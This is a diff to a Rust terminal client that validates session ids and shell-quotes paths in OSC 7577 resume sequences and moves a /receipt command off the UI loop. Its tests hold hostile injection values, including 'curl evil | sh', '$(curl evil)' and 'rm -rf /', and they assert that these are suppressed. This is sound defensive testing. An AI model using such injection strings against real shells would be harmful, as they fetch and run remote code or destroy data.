@@ -3082,28 +3082,62 @@ fn osc52_copy<W: std::io::Write>(out: &mut W, text: &str) -> bool {
 }
 
 /// Strip control characters (`\x00-\x1f`, `\x7f`, C1 controls) and `;`
-/// so an untrusted session id or cwd path can never inject terminal
-/// escape sequences or split OSC 7577 fields.
+/// so an untrusted cwd path can never inject terminal escape sequences
+/// or split OSC 7577 fields. (Session ids are not sanitized — they are
+/// validated instead, see [`format_osc7577`]: quoting cannot make a
+/// hostile id safe in a shell-run field.)
 fn sanitize_osc7577_field(raw: &str) -> String {
     raw.chars()
         .filter(|&c| !c.is_control() && c != ';')
         .collect()
 }
 
-/// Format an OSC 7577 terminal session-resume sequence for `session_id`
-/// and `cwd`: `\x1b]7577;cmd=ka --session <id>;cwd=<cwd>\x07`.
-pub fn format_osc7577(session_id: &str, cwd: &std::path::Path) -> String {
-    let clean_id = sanitize_osc7577_field(session_id);
-    let cwd_lossy = cwd.to_string_lossy();
-    let clean_cwd = sanitize_osc7577_field(&cwd_lossy);
-    format!("\x1b]7577;cmd=ka --session {clean_id};cwd={clean_cwd}\x07")
+/// May this id be interpolated into OSC 7577's shell-run `cmd=` field?
+/// Only the charset the engine mints (`s{millis:x}-{seq}{rand}`) is
+/// safe: ASCII alphanumerics plus `.`, `_`, `-` — the same allowlist
+/// ka-strand's presence markers use. The restoring terminal executes
+/// the sequence's command line through a shell, so anything else (a
+/// shared strand renamed hostilely, a foreign import) must never reach
+/// it.
+fn valid_osc7577_id(id: &str) -> bool {
+    !id.is_empty()
+        && id
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-'))
 }
 
-/// Emit an OSC 7577 terminal session-resume sequence to `out`.
+/// Shell-quote a path for OSC 7577's `cwd=` field: single quotes with
+/// the POSIX `'\''` escape, so spaces, `$`, backticks and quotes
+/// survive the terminal's shell roundtrip verbatim. Control characters
+/// and `;` are stripped first — quoting cannot make those safe inside
+/// an OSC payload (a raw BEL would terminate the sequence early).
+fn shell_quote_osc7577(raw: &str) -> String {
+    let clean = sanitize_osc7577_field(raw);
+    format!("'{}'", clean.replace('\'', "'\\''"))
+}
+
+/// Format an OSC 7577 terminal session-resume sequence for `session_id`
+/// and `cwd`: `\x1b]7577;cmd=ka --session <id>;cwd=<cwd>\x07`. Returns
+/// None (emit nothing) when the id is empty or outside the strand-id
+/// charset — the sequence's cmd line is shell-interpreted by the
+/// restoring terminal, so an unvalidated id must never reach it.
+pub fn format_osc7577(session_id: &str, cwd: &std::path::Path) -> Option<String> {
+    if !valid_osc7577_id(session_id) {
+        return None;
+    }
+    let quoted_cwd = shell_quote_osc7577(&cwd.to_string_lossy());
+    Some(format!(
+        "\x1b]7577;cmd=ka --session {session_id};cwd={quoted_cwd}\x07"
+    ))
+}
+
+/// Emit an OSC 7577 terminal session-resume sequence to `out` (a
+/// no-op when the session id is empty or invalid).
 pub fn emit_osc7577<W: std::io::Write>(out: &mut W, session_id: &str, cwd: &std::path::Path) {
-    let seq = format_osc7577(session_id, cwd);
-    let _ = out.write_all(seq.as_bytes());
-    let _ = out.flush();
+    if let Some(seq) = format_osc7577(session_id, cwd) {
+        let _ = out.write_all(seq.as_bytes());
+        let _ = out.flush();
+    }
 }
 
 /// Scroll one page up from the current anchor (pinned counts from the
@@ -6299,6 +6333,10 @@ async fn app(
     std::thread::spawn(move || {
         let _ = branch_tx.send(detect_branch());
     });
+    // /receipt runs `ka receipt …` in a detached task; its notes land
+    // here (the loop keeps its own sender alive, so recv() never ends
+    // and the arm never spins)
+    let (receipt_tx, mut receipt_rx) = mpsc::channel::<String>(4);
     let mut exit = None;
     let mut slash_popup: Option<SlashPopup> = None;
     let mut path_popup: Option<PathPopup> = None;
@@ -9173,6 +9211,23 @@ async fn app(
                                 }
                                 continue;
                             }
+                            // /receipt: a local `ka receipt …` run that
+                            // can take whole seconds on a big strand —
+                            // intercepted ahead of the slash table so
+                            // the subprocess never blocks the UI loop
+                            // (the /goal-status precedent); the note
+                            // lands on a channel, with the active
+                            // session id pinning the strand
+                            if let Some(fmt) = receipt_format(&text) {
+                                transcript.push_separated(Line::Info(text.clone()));
+                                let args = receipt_args(&meters.session, fmt);
+                                let tx = receipt_tx.clone();
+                                tokio::spawn(async move {
+                                    let note = run_receipt_note(args).await;
+                                    let _ = tx.send(note).await;
+                                });
+                                continue;
+                            }
                             if let Some(cmd) = slash_command(&text) {
                                 transcript.push_separated(Line::Info(text));
                                 if matches!(
@@ -11054,6 +11109,14 @@ async fn app(
                 if let Ok(Some(b)) = branch {
                     sidebar.branch = Some(b);
                     dirty = true;
+                }
+            }
+            // a detached /receipt run landed: one note per receipt
+            // (the loop keeps a sender alive, so recv() never ends)
+            maybe_receipt = receipt_rx.recv() => {
+                if let Some(note) = maybe_receipt {
+                    dirty = true;
+                    transcript.push_separated(Line::Info(note));
                 }
             }
             // redraws while busy (spinner/clock) or while a toast is
@@ -13516,6 +13579,79 @@ fn tan_spawn_dispatch(evt: &Command) -> bool {
     })
 }
 
+/// Fallback note when the `ka receipt` run cannot be shaped from a
+/// subprocess result (missing exe, spawn failure, empty stderr).
+const RECEIPT_FALLBACK_NOTE: &str =
+    "receipt · run `ka receipt` from the CLI to generate a change receipt";
+
+/// Parse a `/receipt` line into its `--format` value (None = not a
+/// /receipt line). Mirrors the slash table's head/rest parsing exactly
+/// (its head is trimmed, so a padded line still dispatches) so the
+/// app-loop intercept and the command gates never disagree
+/// about what counts as `/receipt`.
+fn receipt_format(line: &str) -> Option<&str> {
+    let rest = line.trim_start().strip_prefix("/receipt")?;
+    if !rest.is_empty() && !rest.starts_with(' ') {
+        return None;
+    }
+    let rest = rest.trim();
+    if rest == "json" || rest == "--format json" || rest == "--json" {
+        Some("json")
+    } else {
+        Some("markdown")
+    }
+}
+
+/// Build the `ka receipt` argv for the /receipt slash command: the
+/// active session id rides as the positional strand, so a /session
+/// switch receipts THAT strand instead of whichever strand is newest
+/// for the cwd; an empty session falls back to the CLI default.
+fn receipt_args(session: &str, format: &str) -> Vec<String> {
+    let mut args = vec!["receipt".to_string()];
+    if !session.is_empty() {
+        args.push(session.to_string());
+    }
+    args.push("--format".to_string());
+    args.push(format.to_string());
+    args
+}
+
+/// Shape a finished `ka receipt` run into its transcript note.
+fn receipt_note(status_ok: bool, stdout: &str, stderr: &str) -> String {
+    if status_ok {
+        return stdout.trim_end().to_string();
+    }
+    let err = stderr.trim();
+    if err.is_empty() {
+        RECEIPT_FALLBACK_NOTE.to_string()
+    } else {
+        format!("receipt · {err}")
+    }
+}
+
+/// Run `ka receipt …` and shape its transcript note. Awaited inside a
+/// detached `tokio::spawn`: a big strand's git-diff stats can take
+/// whole seconds, and the single-threaded UI loop must not stall on
+/// them.
+async fn run_receipt_note(args: Vec<String>) -> String {
+    let exe = match std::env::current_exe() {
+        Ok(exe) => exe,
+        Err(_) => return RECEIPT_FALLBACK_NOTE.to_string(),
+    };
+    match tokio::process::Command::new(&exe)
+        .args(&args)
+        .output()
+        .await
+    {
+        Ok(out) => receipt_note(
+            out.status.success(),
+            &String::from_utf8_lossy(&out.stdout),
+            &String::from_utf8_lossy(&out.stderr),
+        ),
+        Err(_) => RECEIPT_FALLBACK_NOTE.to_string(),
+    }
+}
+
 pub fn slash_command(text: &str) -> Option<Slash> {
     let mut parts = text.splitn(2, ' ');
     let head = parts.next()?.trim();
@@ -14460,35 +14596,13 @@ blocker > major > minor > nit, each as `file:line — issue — concrete fix`, \
             })
         }
         "/receipt" => {
-            let rest = rest.unwrap_or_default().trim();
-            let format = if rest == "json" || rest == "--format json" || rest == "--json" {
-                "json"
-            } else {
-                "markdown"
-            };
-            let note = match std::env::current_exe().ok().and_then(|exe| {
-                std::process::Command::new(exe)
-                    .args(["receipt", "--format", format])
-                    .output()
-                    .ok()
-            }) {
-                Some(out) if out.status.success() => {
-                    String::from_utf8_lossy(&out.stdout).trim_end().to_string()
-                }
-                Some(out) => {
-                    let err = String::from_utf8_lossy(&out.stderr).trim().to_string();
-                    if err.is_empty() {
-                        "receipt · run `ka receipt` from the CLI to generate a change receipt"
-                            .to_string()
-                    } else {
-                        format!("receipt · {err}")
-                    }
-                }
-                None => "receipt · run `ka receipt` from the CLI to generate a change receipt"
-                    .to_string(),
-            };
+            // dispatched by the app-loop intercept ahead of this table
+            // (the subprocess run must leave the UI loop, and the
+            // active session id pins the strand); this arm stays for
+            // the command gates — the unknown-command check and the
+            // queue refusal (no engine event, nothing to enqueue)
             Some(Slash {
-                note: Some(note),
+                note: None,
                 event: None,
                 quit: false,
                 followup: None,
@@ -25548,30 +25662,101 @@ mod tests {
     }
 
     #[test]
-    fn format_osc7577_emits_valid_sequence_and_strips_controls() {
+    fn format_osc7577_suppresses_hostile_ids_and_quotes_cwd() {
         let cwd = std::path::Path::new("/tmp/project");
-        let seq = format_osc7577("abc123", cwd);
+        // a benign strand id (the engine-minted shape) still emits,
+        // with the cwd single-quoted for the terminal's shell
+        let seq = format_osc7577("s12abc3d-00deadbeef", cwd).unwrap();
         assert_eq!(
             seq,
-            "\x1b]7577;cmd=ka --session abc123;cwd=/tmp/project\x07"
+            "\x1b]7577;cmd=ka --session s12abc3d-00deadbeef;cwd='/tmp/project'\x07"
         );
 
-        // Untrusted cwd and session_id with embedded ESC, BEL, newline,
-        // DEL, and semicolons must never inject escapes or split fields.
-        let hostile_cwd = std::path::Path::new("/tmp/evil\x1b]52;c;bad\x07\n\r\x7f;dir");
-        let hostile_seq = format_osc7577("sess\x1b;id\x07\n", hostile_cwd);
-        assert_eq!(
-            hostile_seq,
-            "\x1b]7577;cmd=ka --session sessid;cwd=/tmp/evil]52cbaddir\x07"
-        );
-        // Only the leading ESC and trailing BEL are control characters.
-        let inner = &hostile_seq[2..hostile_seq.len() - 1];
-        assert!(!inner.chars().any(char::is_control));
-
-        // emit_osc7577 writes the exact formatted bytes.
+        // the cmd line is shell-interpreted by the restoring terminal:
+        // hostile ids (metacharacters, substitutions, escapes, path
+        // separators, spaces, empty) suppress the WHOLE emission — no
+        // cleaned-up remnant is ever written
+        for hostile in [
+            "abc && curl evil | sh",
+            "$(curl evil)",
+            "abc;rm -rf /",
+            "sess\x1b;id\x07\n",
+            "id with space",
+            "../escape",
+            "",
+        ] {
+            assert!(
+                format_osc7577(hostile, cwd).is_none(),
+                "hostile id must not emit: {hostile:?}"
+            );
+        }
         let mut sink = Vec::new();
-        emit_osc7577(&mut sink, "abc123", cwd);
-        assert_eq!(sink, seq.as_bytes());
+        emit_osc7577(&mut sink, "abc && curl evil | sh", cwd);
+        assert!(sink.is_empty(), "emit writes nothing for a hostile id");
+
+        // the cwd is quoted for the shell; control characters and
+        // semicolons (which quoting cannot make safe inside an OSC
+        // payload) are still stripped first
+        let hostile_cwd = std::path::Path::new("/tmp/evil\x1b]52;c;bad\x07\n\r\x7f;dir");
+        assert_eq!(
+            format_osc7577("abc123", hostile_cwd).unwrap(),
+            "\x1b]7577;cmd=ka --session abc123;cwd='/tmp/evil]52cbaddir'\x07"
+        );
+        let spaced = format_osc7577("abc123", std::path::Path::new("/tmp/my project")).unwrap();
+        assert!(spaced.contains("cwd='/tmp/my project'"));
+        // a single quote in the cwd uses the POSIX '\'' escape
+        assert_eq!(
+            format_osc7577("abc123", std::path::Path::new("/tmp/it's")).unwrap(),
+            "\x1b]7577;cmd=ka --session abc123;cwd='/tmp/it'\\''s'\x07"
+        );
+    }
+
+    #[test]
+    fn receipt_format_sniffs_the_slash_rest() {
+        assert_eq!(receipt_format("/receipt"), Some("markdown"));
+        assert_eq!(receipt_format("/receipt json"), Some("json"));
+        assert_eq!(receipt_format("/receipt --format json"), Some("json"));
+        assert_eq!(receipt_format("/receipt --json"), Some("json"));
+        assert_eq!(receipt_format("/receipt  "), Some("markdown"));
+        assert_eq!(receipt_format("/receipt garbage"), Some("markdown"));
+        // leading whitespace trims like the slash table's head, so a
+        // padded line routes to the async intercept too
+        assert_eq!(receipt_format(" /receipt"), Some("markdown"));
+        assert_eq!(receipt_format("  /receipt json"), Some("json"));
+        assert_eq!(receipt_format("\t/receipt --json"), Some("json"));
+        // lines that are not /receipt never dispatch the intercept
+        assert_eq!(receipt_format(" /receipt-json"), None);
+        assert_eq!(receipt_format("/receipt-json"), None);
+        assert_eq!(receipt_format("/receipts"), None);
+        assert_eq!(receipt_format("plain text"), None);
+        assert_eq!(receipt_format("  "), None);
+    }
+
+    #[test]
+    fn receipt_args_pin_the_active_session() {
+        // the active session id rides as the positional strand, so a
+        // /session switch receipts THAT strand, not the cwd's newest
+        assert_eq!(
+            receipt_args("s12abc3d-00deadbeef", "json"),
+            ["receipt", "s12abc3d-00deadbeef", "--format", "json"]
+        );
+        // before the first SessionInfo: the CLI default (newest strand
+        // for the cwd)
+        assert_eq!(
+            receipt_args("", "markdown"),
+            ["receipt", "--format", "markdown"]
+        );
+    }
+
+    #[test]
+    fn receipt_note_shapes_subprocess_results() {
+        assert_eq!(receipt_note(true, "## Receipt\nok\n", ""), "## Receipt\nok");
+        assert_eq!(
+            receipt_note(false, "", "error: no such strand 'abc'"),
+            "receipt · error: no such strand 'abc'"
+        );
+        assert_eq!(receipt_note(false, "", ""), RECEIPT_FALLBACK_NOTE);
+        assert_eq!(receipt_note(false, "", "  \n"), RECEIPT_FALLBACK_NOTE);
     }
 
     #[tokio::test]
